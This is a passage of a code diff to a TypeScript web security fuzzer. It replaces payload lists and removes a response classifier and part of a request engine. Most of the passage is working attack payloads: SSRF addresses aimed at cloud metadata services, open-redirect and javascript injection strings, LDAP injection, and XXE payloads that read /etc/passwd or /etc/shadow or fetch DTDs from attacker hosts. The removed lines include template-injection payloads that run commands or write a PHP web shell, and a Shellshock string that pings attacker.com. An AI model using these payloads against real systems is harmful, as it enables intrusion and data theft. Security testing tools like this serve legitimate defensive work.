-  'http://localhost.xip.io',
+  'http://0177.0.0.1',
+  
+  // Bypass techniques
+  'http://localdev',
+  'http://127.1',
+  'http://2130706433',  // Decimal IP for 127.0.0.1
+  'http://0x7f000001',   // Hex IP
+  'http://0x7f.0.0.1',
+  'http://127.0.0.1.nip.io',
   'http://127.0.0.1.xip.io',
-  // Cloud metadata
-  'http://169.254.169.254/latest/meta-data/',
+  'http://customer1.app.internal',
+  'http://metadata.google.internal',
+  'http://169.254.169.254/latest/meta-data/',  // AWS metadata
   'http://169.254.169.254/latest/user-data/',
-  'http://169.254.169.254/latest/meta-data/iam/security-credentials/',
-  'http://metadata.google.internal/computeMetadata/v1/',
-  'http://metadata.google.internal/computeMetadata/v1/project/attributes/',
   'http://100.100.100.200/latest/meta-data/',   // Alibaba Cloud
-  'http://169.254.170.2/',                      // Oracle Cloud
+  
+  // URL parsing tricks
+  'http://google.com@127.0.0.1',
+  'http://google.com#@127.0.0.1',
+  'http://127.0.0.1#google.com',
+  'http://127.0.0.1\.google.com',
+  'http://google.com\@127.0.0.1',
+  
   // Protocol smuggling
   'file:///etc/passwd',
-  'file://localhost/etc/passwd',
-  'dict://127.0.0.1:6379/INFO',
-  'gopher://127.0.0.1:6379/_INFO',
-  'ftp://127.0.0.1:21',
-  'tftp://127.0.0.1:69',
-  'ldap://127.0.0.1:389',
-  'smtp://127.0.0.1:25',
-  // Bypass techniques
-  'http://localhost%23@evil.com',
-  'http://evil.com@localhost',
-  'http://localhost.evil.com',
-  'http://localhost#.evil.com',
-  'http://evil.com%00@localhost',
-  'http://localhost:.80',
-  'http://localhost:/',
-  'http:\\\\localhost\\',
-  'http://locall\\host',
-  'http://locahost',
-  'http://localho st',
-  'http://local host',
-  // IPv6 mapped
-  'http://[::ffff:127.0.0.1]',
-  'http://[0000:0000:0000:0000:0000:ffff:7f00:0001]'
+  'file:///etc/passwd',
+  'dict://127.0.0.1:11211/stat',
+  'gopher://127.0.0.1:25/',
+  'ftp://127.0.0.1:21/',
+  
+  // DNS rebinding patterns
+  'http://attacker.com/#@internal.service',
+  'http://internal.service@attacker.com',
+  
+  // Redirect-based
+  'https://bit.ly/test',
+  'https://tinyurl.com/test',
+  'https://goo.gl/test',
 ];
 
-/** Open Redirect payloads */
-const OPEN_REDIRECT_PAYLOADS = [
+/**
+ * Open Redirect payloads
+ */
+const OPEN_REDIRECT_PAYLOADS: string[] = [
   '//evil.com',
   '///evil.com',
-  '////evil.com',
+  '//evil.com/%2f..',
   '/\\/evil.com',
-  '/\\evil.com',
   'https://evil.com',
-  'http://evil.com',
-  '//evil.com/',
-  '///evil.com/',
-  'https:evil.com',
-  'http:evil.com',
-  'https:/evil.com',
-  'http:/evil.com',
-  'https://evil.com@legit.com',
-  'http://evil.com@legit.com',
-  '//evil.com@legit.com',
-  '/\evil.com',
-  '/\evil.com/',
-  '\/\/evil.com/',
-  '/\/evil.com/',
-  'https://legit.com.evil.com',
-  'https://legit.com/evil.com',
-  'https://legit.com#evil.com',
-  'https://legit.com/.evil.com',
-  'https://legit.com?evil.com',
-  'https://legit.com\@evil.com',
-  'https://legit.com\/@evil.com',
-  'https://legit.com/@evil.com',
-  'https://legit.com@//evil.com',
-  'https://legit.com\\@evil.com',
-  'javascript:window.location.href="https://evil.com"',
-  'data:text/html,<script>window.location.href="https://evil.com"</script>',
-  '%0d%0aLocation:%20https://evil.com',
-  '%0d%0alocation:%20https://evil.com',
-  '%0d%0a%0d%0a<SCRIPT>alert(document.location="https://evil.com")</SCRIPT>',
-  'https://evil.com%2f%2e%2e',
-  'https://evil.com/%2f..',
+  '//evil.com',
+  '//evil.com/path',
   '/redirect?url=https://evil.com',
   '/redirect?url=//evil.com',
   '/redirect?url=/\\evil.com',
-  '/out?to=//evil.com',
-  '/out?to=\\/evil.com',
-  '/next=https://evil.com',
-  '/url=//evil.com',
-  '/target=//evil.com',
-  '/rurl=//evil.com',
-  '/dest=//evil.com',
-  '/redir=//evil.com',
-  '/return_to=//evil.com',
-  '/return_url=//evil.com',
-  '/goto=//evil.com',
-  '/link=//evil.com',
-  '/continue=//evil.com',
-  '/domain=//evil.com',
-  '/callback_url=//evil.com'
+  '/redirect?url=%0a/javascript:alert(1)',
+  '/redirect?url=%0djavascript:alert(1)',
+  '/redirect?url=data:text/html,<script>alert(1)</script>',
+  '/redirect?url=jAvAsCrIpT:alert(1)',
+  'javascript:alert(document.domain)',
+  'javascript:alert(1)',
+  '\t//evil.com',
+  '\n//evil.com',
+  '\r//evil.com',
+  'https:evil.com',
+  'https:/evil.com',
+  'https:\\evil.com',
+  '////evil.com',
+  'https://evil.com@legit.com',
+  'https://legit.com@evil.com',
+  '/\evil.com',
+  '\/\/evil.com',
+  'https:// legitimate.com',
+  'https:// .evil.com',
+  '%2f%2fevil.com',
+  '%2f%2fevil.com%2f',
+  '%0d%0aLocation:%20https://evil.com',
+  '%0d%0alocation:%20https://evil.com',
 ];
 
-/** SSTI (Server-Side Template Injection) payloads */
-const SSTI_PAYLOADS = [
-  // Jinja2
-  '{{7*7}}',
-  '{{config}}',
-  '{{self.__init__.__globals__}}',
-  "{{''.__class__.__mro__[1].__subclasses__()}}",
-  "{{''.__class__.__mro__[2].__subclasses__()[40]('/etc/passwd').read()}}",
-  "{% for c in [].__class__.__base__.__subclasses__() %}{% if c.__name__=='catch_warnings' %}{{ c.__init__.__globals__['__builtins__'].eval(\"__import__('os').popen('id').read()\") }}{% endif %}{% endfor %}",
-  // Twig
-  '{{_self.env.display("id")}}',
-  '{{_self.env.registerUndefinedFilterCallback("exec")}}{{_self.env.getFilter("id")}}',
-  // FreeMarker
-  '${"freemarker.template.utility.Execute"?new()("id")}',
-  // Velocity
-  '#set($x=\'\')##$x.class.forName("java.lang.Runtime").getRuntime().exec("id")',
-  // Mako
-  '${__import__("os").popen("id").read()}',
-  // Smarty
-  '{php}echo system(\'id\');{/php}',
-  '{Smarty_Internal_Write_File::writeFile($SCRIPT_NAME,"<?php passthru($_GET[\'cmd\']); ?>",self::clearConfig())}',
-  // ERB (Ruby)
-  '<%= system("id") %>',
-  // Tornado
-  '{% module M %} {% end %}',
-  // Django
-  '{% debug %}',
-  // General template markers
-  '${7*7}',
-  '#{7*7}',
-  '<%= 7*7 %}',
-  '${{7*7}}',
-  'a{{7*7}}b',
-  '${"aaaa".toUpperCase()}',
-  '#{"aaaa".toUpperCase()}',
-  '<%= "aaaa".toUpperCase() %>'
-].map(p => String(p));
-
-/** User-Agent payloads */
-const USER_AGENT_PAYLOADS = [
-  // Standard browsers
-  'Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36',
-  'Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36',
-  'Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36',
-  'Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:121.0) Gecko/20100101 Firefox/121.0',
-  'Mozilla/5.0 (Macintosh; Intel Mac OS X 14.2; rv:121.0) Gecko/20100101 Firefox/121.0',
-  // Mobile
-  'Mozilla/5.0 (iPhone; CPU iPhone OS 17_2 like Mac OS X) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/17.2 Mobile/15E148 Safari/604.1',
-  'Mozilla/5.0 (Linux; Android 14; Pixel 8 Pro) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Mobile Safari/537.36',
-  // Bots/Crawlers
-  'Googlebot/2.1 (+http://www.google.com/bot.html)',
-  'Mozilla/5.0 (compatible; bingbot/2.0; +http://www.bing.com/bingbot.htm)',
-  'Mozilla/5.0 (compatible; AhrefsBot/7.0; +http://www.ahrefs.com/robot/)',
-  'facebookexternalhit/1.1 (+http://www.facebook.com/externalhit_uatext.php)',
-  // Security tools
-  'Mozilla/5.0 (compatible; Nikto/2.1.6)',
-  'Mozilla/5.0 (compatible; Nmap Scripting Engine; https://nmap.org/book/nse.html)',
-  'Mozilla/5.0 (compatible; w3af/2.0.0)',
-  'SQLMap/1.7.2#stable (http://sqlmap.org)',
-  // Empty/missing
-  '',
-  ' ',
-  // Malformed
-  '() { :; }; /bin/ping -c 1 attacker.com',  // Shellshock test
-  '<?php phpinfo(); ?>',
-  '<script>alert(1)</script>',
-  '../../etc/passwd',
-  // Custom
-  'SecurityAuditTool/1.0',
-  'PenetrationTest/1.0',
-  'VulnerabilityScanner/1.0'
+/**
+ * LDAP Injection payloads
+ */
+const LDAP_INJECTION_PAYLOADS: string[] = [
+  '*',
+  ')(|(uid=*',
+  '*)(&(uid=*',
+  '*)(uid=*))(|(uid=*',
+  'admin)(|(password=*',
+  '*)(cn=*))(|(cn=*',
+  ')(password=*))',
+  '*)(objectClass=*',
+  '*)(objectClass=*))(|(objectClass=*',
+  '*))(&(|(cn=',
+  '*)(uid=*)(objectClass=*))(|(uid=*',
+  'admin))(&(|',
+  '*)(!(objectClass=*',
+  ')(|(password=*',
+  '*(|(mail=*',
+  '*)(|(objectclass=*',
+  '(cn=*))(|(cn=*',
+  '(objectClass=*))(|(objectClass=*',
+  // Blind LDAP injection
+  ')(uid=*))(&(uid=1',
+  '*)(uid=foo)(fakePassword=*))',
+  // Login bypass
+  '*)(uid=*))(uid=*))(*',
+  'admin)(|(password=password)',
+  '*)(&(cn=*',
+  '*)(cn=*))(|(cn=*',
 ];
 
-/** Header-related payloads */
-const HEADER_PAYLOADS = [
-  'X-Forwarded-For: 127.0.0.1',
-  'X-Forwarded-For: ::1',
-  'X-Forwarded-For: 169.254.169.254',
-  'X-Forwarded-Host: evil.com',
-  'X-Forwarded-Server: evil.com',
-  'X-Forwarded-Scheme: https',
-  'X-Forwarded-Proto: https',
-  'X-Forwarded-SSL: on',
-  'X-Original-URL: /admin',
-  'X-Rewrite-URL: /admin',
-  'X-Original-Host: admin',
-  'X-Host: admin',
-  'X-Forwarded-Prefix: /admin',
-  'Accept-Encoding: gzip, deflate, br',
-  'Accept-Language: en-US,en;q=0.9',
-  'Connection: keep-alive',
-  'Cache-Control: no-cache',
-  'Pragma: no-cache',
-  'Origin: https://evil.com',
-  'Referer: https://evil.com',
-  'Cookie: session=test; admin=true',
-  'Authorization: Basic YWRtaW46cGFzc3dvcmQ=',
-  'Authorization: Bearer eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.test',
-  'Content-Type: application/x-www-form-urlencoded',
-  'Content-Type: multipart/form-data',
-  'Content-Type: application/json',
-  'X-Requested-With: XMLHttpRequest',
-  'X-HTTP-Method-OVERRIDE: PUT',
-  'X-HTTP-Method: DELETE',
-  'X-Method-Override: PUT',
-  'If-None-Match: "*',
-  'If-Match: "*',
-  'Range: bytes=0-*,,-1',
-  'Expect: 100-continue',
-  'TE: deflate',
-  'Upgrade-Insecure-Requests: 1',
-  'Sec-Fetch-Dest: document',
-  'Sec-Fetch-Mode: navigate',
-  'Sec-Fetch-Site: none',
-  'Sec-Fetch-User: ?1',
-  'Save-Data: on',
-  'DNT: 1',
-  'Insomnia/2023.5.128'
+/**
+ * XXE payloads - XML External Entity injection
+ */
+const XXE_PAYLOADS: string[] = [
+  // Basic entity test
+  '<?xml version="1.0"?><!DOCTYPE foo [<!ENTITY xxe SYSTEM "file:///etc/passwd">]><root>&xxe;</root>',
+  '<?xml version="1.0"?><!DOCTYPE foo [<!ENTITY xxe SYSTEM "file:///etc/shadow">]><root>&xxe;</root>',
+  '<?xml version="1.0"?><!DOCTYPE foo [<!ENTITY xxe SYSTEM "file:///windows/win.ini">]><root>&xxe;</root>',
+  
+  // Parameter entities
+  '<?xml version="1.0"?><!DOCTYPE foo [<!ENTITY % xxe SYSTEM "file:///etc/passwd">%xxe;]><root></root>',
+  
+  // External DTD
+  '<?xml version="1.0"?><!DOCTYPE foo [<!ENTITY % xxe SYSTEM "http://attacker.com/evil.dtd">%xxe;]><root></root>',
+  
+  // UTF-7 encoded
+  '+ADw-!DOCTYPE foo [+ADw-!ENTITY xxe SYSTEM "file:///etc/passwd"+AD4-]+ADw-root+AD4-&xxe;+ADw-/root+AD4-',
+  
+  // Base64 encoded wrapper
+  '<?xml version="1.0" encoding="utf-8"?><!DOCTYPE data [<!ENTITY file SYSTEM "php://filter/read=convert.base64-encode/resource=/etc/passwd">]><data>&file;</data>',
+  
+  // Entity expansion (billion laughs variant)
+  '<?xml version="1.0"?><!DOCTYPE lolz [<!ENTITY lol "lol"><!ENTITY lol2 "&lol;&lol;"><!ENTITY lol3 "&lol2;&lol2;"><!ENTITY lol4 "&lol3;&lol3;">]><lolz>&lol4;</lolz>',
+  
+  // SOAP envelope
+  '<?xml version="1.0"?><soap:Envelope xmlns:soap="http://schemas.xmlsoap.org/soap/envelope/"><soap:Body><!DOCTYPE foo [<!ENTITY xxe SYSTEM "file:///etc/passwd">]><test>&xxe;</test></soap:Body></soap:Envelope>',
+  
+  // SVG vector
+  '<?xml version="1.0" standalone="no"?><!DOCTYPE svg PUBLIC "-//W3C//DTD SVG 1.1//EN" "http://www.w3.org/Graphics/SVG/1.1/DTD/svg11.dtd"[<!ENTITY xxe SYSTEM "file:///etc/passwd">]><svg xmlns="http://www.w3.org/2000/svg">&xxe;</svg>',
+  
+  // OOB (Out of Band) XXE
+  '<?xml version="1.0"?><!DOCTYPE foo [<!ENTITY % xxe SYSTEM "http://ATTACKER.COM/xxe.dtd">%xxe;]><root>test</root>',
+  '<?xml version="1.0"?><!DOCTYPE foo [<!ENTITY % file SYSTEM "php://filter/read=convert.base64-encode/resource=/etc/passwd"><!ENTITY % dtd SYSTEM "http://ATTACKER.COM/evil.dtd">%dtd;]><root></root>',
 ];
 
 // ============================================================================
-// Payload Set Registry
+// Payload Registry
 // ============================================================================
 
-/** All available payload sets indexed by name */
-const PAYLOAD_SETS: Record<PayloadSetName, string[]> = {
-  path_traversal: PATH_TRAVERSAL_PAYLOADS,
-  sql_injection: SQL_INJECTION_PAYLOADS,
-  xss: XSS_PAYLOADS,
-  command_injection: COMMAND_INJECTION_PAYLOADS,
-  common_files: COMMON_FILENAMES,
-  numbers: NUMBER_PAYLOADS,
-  characters: CHARACTER_PAYLOADS,
-  fuzzdb_paths: FUZZDB_PATHS,
-  fuzzdb_params: FUZZDB_PARAMS,
-  lfi: LFI_PAYLOADS,
-  ssrf: SSRF_PAYLOADS,
-  open_redirect: OPEN_REDIRECT_PAYLOADS,
-  ssti: SSTI_PAYLOADS,
-  user_agents: USER_AGENT_PAYLOADS,
-  headers: HEADER_PAYLOADS,
-  all: [
-    ...PATH_TRAVERSAL_PAYLOADS.slice(0, 50),
-    ...SQL_INJECTION_PAYLOADS.slice(0, 30),
-    ...XSS_PAYLOADS.slice(0, 30),
-    ...COMMAND_INJECTION_PAYLOADS.slice(0, 20),
-    ...COMMON_FILENAMES,
-    ...FUZZDB_PATHS,
-    ...FUZZDB_PARAMS,
-    ...LFI_PAYLOADS.slice(0, 30),
-    ...SSRF_PAYLOADS.slice(0, 30),
-    ...OPEN_REDIRECT_PAYLOADS.slice(0, 20)
-  ]
+/** Map of mutation types to their payload sets */
+const PAYLOAD_REGISTRY: Record<MutationType, string[]> = {
+  [MutationType.SQL_INJECTION]: SQL_INJECTION_PAYLOADS,
+  [MutationType.XSS]: XSS_PAYLOADS,
+  [MutationType.PATH_TRAVERSAL]: PATH_TRAVERSAL_PAYLOADS,
+  [MutationType.COMMAND_INJECTION]: COMMAND_INJECTION_PAYLOADS,
+  [MutationType.SPECIAL_CHARS]: SPECIAL_CHAR_PAYLOADS,
+  [MutationType.FORMAT_STRING]: FORMAT_STRING_PAYLOADS,
+  [MutationType.NULL_BYTES]: NULL_BYTE_PAYLOADS,
+  [MutationType.BUFFER_OVERFLOW]: BUFFER_OVERFLOW_PAYLOADS,
+  [MutationType.SSTI]: SSTI_PAYLOADS,
+  [MutationType.SSRF]: SSRF_PAYLOADS,
+  [MutationType.OPEN_REDIRECT]: OPEN_REDIRECT_PAYLOADS,
+  [MutationType.LDAP_INJECTION]: LDAP_INJECTION_PAYLOADS,
+  [MutationType.XXE]: XXE_PAYLOADS,
+  [MutationType.ALL]: [
+    ...SQL_INJECTION_PAYLOADS.slice(0, 15),
+    ...XSS_PAYLOADS.slice(0, 15),
+    ...PATH_TRAVERSAL_PAYLOADS.slice(0, 15),
+    ...COMMAND_INJECTION_PAYLOADS.slice(0, 10),
+    ...SPECIAL_CHAR_PAYLOADS,
+    ...FORMAT_STRING_PAYLOADS,
+    ...NULL_BYTE_PAYLOADS,
+    ...BUFFER_OVERFLOW_PAYLOADS.slice(0, 5),
+    ...SSTI_PAYLOADS.slice(0, 10),
+    ...SSRF_PAYLOADS.slice(0, 10),
+    ...OPEN_REDIRECT_PAYLOADS.slice(0, 10),
+  ],
 };
 
 // ============================================================================
-// Response Classification Logic
+// Utility Functions
 // ============================================================================
 
-/**
- * Classify a response as potentially interesting/suspicious
- * @param result - The fuzz result to classify
- * @returns Classification with optional reason
- */
-function classifyResponse(result: FuzzResult): { classification: ResponseClassification; reason?: string } {
-  const reasons: string[] = [];
-  
-  // Check for error messages indicating potential vulnerability
-  const sqlErrorPatterns = [
-    /sql syntax/i, /mysql/i, /sqlite/i, /postgresql/i, /oracle/i,
-    /unclosed quotation mark/i, /quoted string not properly terminated/i,
-    /mysql_fetch_array/i, /mysql_num_rows/i, /mysql_result/i,
-    /ORA-\d+/i, /PLS-/i, /Microsoft OLE DB Provider for ODBC Drivers/i,
-    /PostgreSQL.*ERROR/i, /Warning.*pg_/i, /valid PostgreSQL result/i,
-    /SQLite\/JDBCDriver/i, /System\.Data\.SQLite/i, /SQLiteException/i,
-    /SQLSTATE\[/i, /Warning.*mysqli_/i, /Warning.*mysql_/i
-  ];
-  
-  const xssPatterns = [
-    /<script[^>]*>.*<\/script>/i,
-    /on(error|load|click|mouseover|focus|blur)\s*=/i,
-    /javascript\s*:/i,
-    /alert\s*\(/i,
-    /document\.cookie/i,
-    /document\.location/i
-  ];
-  
-  const pathTraversalPatterns = [
-    /root:.*:.*:.*:/i,           // /etc/passwd format
-    /no such file or directory/i,
-    /permission denied/i,
-    /cannot find/i,
-    /failed to open stream/i,
-    /include_path/i,
-    /warning.*include/i,
-    /require\(.*\).*failed to open/i
-  ];
-  
-  const infoDisclosurePatterns = [
-    /stack trace/i, /exception/i, /error in your SQL syntax/i,
-    /fatal error/i, /warning\:/i, /notice\:/i,
-    /deprecated/i, /strict standards/i,
-    /internal server error/i, /application error/i,
-    /debug/i, /traceback/i, /stack overflow/i
-  ];
-  
-  const bodyText = result.bodyPreview.toLowerCase();
-  
-  // Check each pattern type
-  if (sqlErrorPatterns.some(p => p.test(bodyText))) {
-    reasons.push('Potential SQL error in response');
-  }
-  
-  if (xssPatterns.some(p => p.test(bodyText))) {
-    reasons.push('Potential XSS reflection detected');
-  }
-  
-  if (pathTraversalPatterns.some(p => p.test(bodyText))) {
-    reasons.push('Possible file disclosure');
-  }
-  
-  if (infoDisclosurePatterns.some(p => p.test(bodyText))) {
-    reasons.push('Information disclosure possible');
-  }
-  
-  // Status code based classification
-  if ([500, 502, 503, 504].includes(result.statusCode)) {
-    reasons.push(`Server error (${result.statusCode})`);
-  }
-  
-  if (result.statusCode === 401 || result.statusCode === 403) {
-    reasons.push(`Access control response (${result.statusCode})`);
-  }
-  
-  // Size anomalies (very small or very large responses can be interesting)
-  if (result.contentLength > 0 && result.contentLength < 100) {
-    reasons.push('Unusually small response');
-  }
-  
-  if (result.contentLength > 100000) {
-    reasons.push('Unusually large response');
-  }
-  
-  // Time-based detection
-  if (result.responseTime > 5000) {
-    reasons.push('Slow response (possible time-based attack)');
-  }
-  
-  // Content-type anomalies
-  if (result.contentType && (
-    result.contentType.includes('text/plain') ||
-    result.contentType.includes('application/json')
-  ) && [200, 301, 302].includes(result.statusCode)) {
-    // JSON/plain text responses might leak data
-  }
-  
-  // Determine final classification
-  if (reasons.length >= 3 || 
-      sqlErrorPatterns.some(p => p.test(bodyText)) ||
-      xssPatterns.some(p => p.test(bodyText)) ||
-      pathTraversalPatterns.some(p => p.test(bodyText))) {
-    return { classification: ResponseClassification.VULNERABLE, reason: reasons.join('; ') };
-  }
-  
-  if (reasons.length >= 2 || result.statusCode === 500) {
-    return { classification: ResponseClassification.SUSPICIOUS, reason: reasons.join('; ') };
-  }
-  
-  if (reasons.length > 0 || 
-      [401, 403, 301, 302, 307].includes(result.statusCode)) {
-    return { classification: ResponseClassification.INTERESTING, reason: reasons.join('; ') || 'Notable response characteristics' };
-  }
-  
-  return { classification: ResponseClassification.NORMAL };
+function generateId(): string {
+  return `fuzz-${Date.now()}-${Math.random().toString(36).substring(2, 10)}`;
 }
 
-/**
- * Count words in a string
- * @param text - Text to count words in
- * @returns Word count
- */
+function getTimestamp(): string {
+  return new Date().toISOString();
+}
+
+function truncate(str: string, maxLength: number = 300): string {
+  if (!str) return '';
+  return str.length > maxLength ? str.substring(0, maxLength) + '...' : str;
+}
+
 function countWords(text: string): number {
   if (!text) return 0;
   return text.split(/\s+/).filter(w => w.length > 0).length;
 }
 
-/**
- * Count lines in a string
- * @param text - Text to count lines in
- * @returns Line count
- */
 function countLines(text: string): number {
   if (!text) return 0;
   return text.split('\n').length;
 }
 
 // ============================================================================
-// Main Fuzzer Class
+// Real HTTP Request Function
 // ============================================================================
 
-/**
- * FuzzEngine - Main class for security fuzzing operations
- * Provides comprehensive fuzzing capabilities with multiple payload types
- */
-class FuzzEngine {
-  private sessions: Map<string, FuzzSession> = new Map();
-  private sessionCounter: number = 0;
-
-  /**
-   * Generate a unique session ID
-   * @returns Session ID string
-   */
-  private generateSessionId(): string {
-    this.sessionCounter++;
-    return `fuzz_${Date.now()}_${this.sessionCounter}_${Math.random().toString(36).substring(2, 8)}`;
-  }
-
-  /**
-   * Generate a unique result ID
-   * @returns Result ID string
-   */
-  private generateResultId(): string {
-    return `res_${Date.now()}_${Math.random().toString(36).substring(2, 12)}`;
-  }
-
-  /**
-   * Get payloads based on configuration
-   * @param config - Fuzz configuration
-   * @returns Array of payloads to use
-   */
-  private getPayloads(config: FuzzConfig): string[] {
-    // Custom payloads take precedence
-    if (config.customPayloads && config.customPayloads.length > 0) {
-      return config.customPayloads;
-    }
-    
-    // Explicit payloads
-    if (config.payloads && config.payloads.length > 0) {
-      return config.payloads;
-    }
-    
-    // Named payload set
-    if (config.payloadSet && PAYLOAD_SETS[config.payloadSet]) {
-      return PAYLOAD_SETS[config.payloadSet];
-    }
-    
-    // Default to small set of common payloads
-    return [...COMMON_FILENAMES.slice(0, 50), ...NUMBER_PAYLOADS.slice(0, 100)];
-  }
-
-  /**
-   * Build request URL based on fuzz type and payload
-   * @param config - Fuzz configuration
-   * @param payload - Current payload value
-   * @returns Full URL and any additional options
-   */
-  private buildRequest(
-    config: FuzzConfig,
-    payload: string
-  ): { url: string; headers: Record<string, string>; body?: string | undefined } {
-    let url = config.targetUrl;
-    const headers = { ...(config.headers || {}) };
-    let body: string | undefined;
-
-    switch (config.fuzzType) {
-      case FuzzType.URL_PATH:
-        // Replace FUZZ marker or append to path
-        if (url.includes('FUZZ')) {
-          url = url.replace('FUZZ', encodeURIComponent(payload));
-        } else {
-          // Append as path segment
-          const base = url.replace(/\/+$/, '');
-          url = `${base}/${encodeURIComponent(payload)}`;
-        }
-        break;
-
-      case FuzzType.QUERY_PARAM:
-        // Add or replace query parameter
-        const paramName = config.position || 'param';
-        const urlObj = new URL(url);
-        urlObj.searchParams.set(paramName, payload);
-        url = urlObj.toString();
-        break;
-
-      case FuzzType.POST_DATA:
-        // Replace FUZZ in body or use as field value
-        if (typeof config.body === 'string') {
-          body = config.body.replace('FUZZ', payload);
-        } else if (config.body && typeof config.body === 'object') {
-          const fieldName = config.position || 'field';
-          body = JSON.stringify({ ...config.body, [fieldName]: payload });
-        } else {
-          const fieldName = config.position || 'field';
-          body = `${fieldName}=${encodeURIComponent(payload)}`;
-        }
-        
-        if (!headers['Content-Type']) {
-          headers['Content-Type'] = 'application/x-www-form-urlencoded';
-        }
-        break;
-
-      case FuzzType.HEADER:
-        // Set header value
-        const headerName = config.position || 'X-Custom-Header';
-        headers[headerName] = payload;
-        break;
-
-      case FuzzType.JSON_FIELD:
-        // Inject into JSON body
-        if (typeof config.body === 'string') {
-          try {
-            const jsonBody = JSON.parse(config.body);
-            const fieldName = config.position || 'field';
-            jsonBody[fieldName] = payload;
-            body = JSON.stringify(jsonBody);
-          } catch {
-            body = config.body.replace('FUZZ', payload);
-          }
-        } else {
-          const fieldName = config.position || 'field';
-          body = JSON.stringify({ ...(config.body as Record<string, unknown>), [fieldName]: payload });
-        }
-        
-        headers['Content-Type'] = 'application/json';
-        break;
-
-      case FuzzType.FORM_FIELD:
-        // Form data style
-        const formField = config.position || 'field';
-        body = `${formField}=${encodeURIComponent(payload)}`;
-        headers['Content-Type'] = 'application/x-www-form-urlencoded';
-        break;
-    }
-
-    return { url, headers, body };
-  }
-
-  /**
-   * Execute a single fuzz request
-   * @param config - Fuzz configuration
-   * @param payload - Current payload
-   * @returns Fuzz result or null if filtered out
-   */
-  private async executeRequest(
-    config: FuzzConfig,
-    payload: string
-  ): Promise<FuzzResult | null> {
-    const startTime = performance.now();
-    
-    try {
-      const { url, headers, body } = this.buildRequest(config, payload);
-      
-      const controller = new AbortController();
-      const timeoutId = setTimeout(() => controller.abort(), config.timeout || 10000);
-      
-      const requestOptions: RequestInit = {
-        method: config.method || (body ? 'POST' : 'GET'),
-        headers: {
-          'User-Agent': 'FuzzEngine/1.0 (Security Audit Tool)',
-          'Accept': '*/*',
-          ...headers
-        },
-        signal: controller.signal,
-        redirect: config.followRedirects !== false ? 'follow' : 'manual',
-        verbose: false
-      };
-
-      if (body && ['POST', 'PUT', 'PATCH'].includes(requestOptions.method || '')) {
-        requestOptions.body = body;
-      }
-
-      const response = await fetch(url, requestOptions);
-      
-      clearTimeout(timeoutId);
-      
-      const endTime = performance.now();
-      const responseTime = Math.round(endTime - startTime);
-      
-      // Get response details
-      const statusCode = response.status;
-      const contentType = response.headers.get('content-type');
-      
-      let contentLength = 0;
-      const clHeader = response.headers.get('content-length');
-      if (clHeader) {
-        contentLength = parseInt(clHeader, 10) || 0;
-      }
-      
-      // Get response body (limited preview)
-      let bodyPreview = '';
-      let wordCount = 0;
-      let lineCount = 0;
-      
-      try {
-        const responseText = await response.text();
-        bodyPreview = responseText.substring(0, config.bodyPreviewLength || 500);
-        wordCount = countWords(bodyPreview);
-        lineCount = countLines(bodyPreview);
-        
-        // Update content length from actual body
-        if (contentLength === 0) {
-          contentLength = new TextEncoder().encode(responseText).length;
-        }
-      } catch {
-        // Could not read body
-        bodyPreview = '';
-      }
-      
-      // Extract all headers
-      const responseHeaders: Record<string, string> = {};
-      response.headers.forEach((value, key) => {
-        responseHeaders[key] = value;
-      });
-      
-      // Get redirect URL
-      let redirectUrl: string | null = null;
-      if ([301, 302, 303, 307, 308].includes(statusCode)) {
-        redirectUrl = response.headers.get('location') || null;
-      }
-      
-      // Build result object
-      const result: FuzzResult = {
-        id: this.generateResultId(),
-        payload,
-        payloadType: config.fuzzType,
-        url,
-        method: requestOptions.method || 'GET',
-        statusCode,
-        statusText: this.getStatusText(statusCode),
-        classification: ResponseClassification.NORMAL,
-        contentLength,
-        words: wordCount,
-        lines: lineCount,
-        responseTime,
-        contentType,
-        headers: responseHeaders,
-        redirectUrl,
-        bodyPreview,
-        timestamp: new Date(),
-        matchedFilters: [],
-        isInteresting: false
-      };
-      
-      // Apply filters
-      if (!this.passesFilters(result, config)) {
-        return null;
-      }
-      
-      // Auto-classify if enabled
-      if (config.autoClassify !== false) {
-        const classification = classifyResponse(result);
-        result.classification = classification.classification;
-        result.isInteresting = classification.classification !== ResponseClassification.NORMAL;
-        if (classification.reason) {
-          result.interestReason = classification.reason;
-        }
-      }
-      
-      return result;
-      
-    } catch (error) {
-      const endTime = performance.now();
-      const responseTime = Math.round(endTime - startTime);
-      
-      if (error instanceof Error && error.name === 'AbortError') {
-        return null; // Timeout
-      }
-      
-      // Return error result for network issues
-      return {
-        id: this.generateResultId(),
-        payload,
-        payloadType: config.fuzzType,
-        url: config.targetUrl,
-        method: config.method || 'GET',
-        statusCode: 0,
-        statusText: 'Network Error',
-        classification: ResponseClassification.ERROR,
-        contentLength: 0,
-        words: 0,
-        lines: 0,
-        responseTime,
-        contentType: null,
-        headers: {},
-        redirectUrl: null,
-        bodyPreview: error instanceof Error ? error.message : 'Unknown error',
-        timestamp: new Date(),
-        matchedFilters: [],
-        isInteresting: false,
-        interestReason: 'Network/request error occurred'
-      };
-    }
-  }
-
-  /**
-   * Get standard HTTP status text
-   * @param statusCode - HTTP status code
-   * @returns Status text
-   */
-  private getStatusText(statusCode: number): string {
-    const texts: Record<number, string> = {
-      200: 'OK', 201: 'Created', 204: 'No Content',
-      301: 'Moved Permanently', 302: 'Found', 304: 'Not Modified',
-      400: 'Bad Request', 401: 'Unauthorized', 403: 'Forbidden',
-      404: 'Not Found', 405: 'Method Not Allowed', 429: 'Too Many Requests',
-      500: 'Internal Server Error', 502: 'Bad Gateway', 503: 'Service Unavailable',
-      504: 'Gateway Timeout'
-    };
-    return texts[statusCode] || 'Unknown';
-  }
-
-  /**
-   * Check if result passes configured filters
-   * @param result - Fuzz result to check
-   * @param config - Configuration with filters
-   * @returns True if passes filters
-   */
-  private passesFilters(result: FuzzResult, config: FuzzConfig): boolean {
-    // Status code filters
-    if (config.filterStatusCodes?.length && !config.filterStatusCodes.includes(result.statusCode)) {
-      return false;
-    }
-    
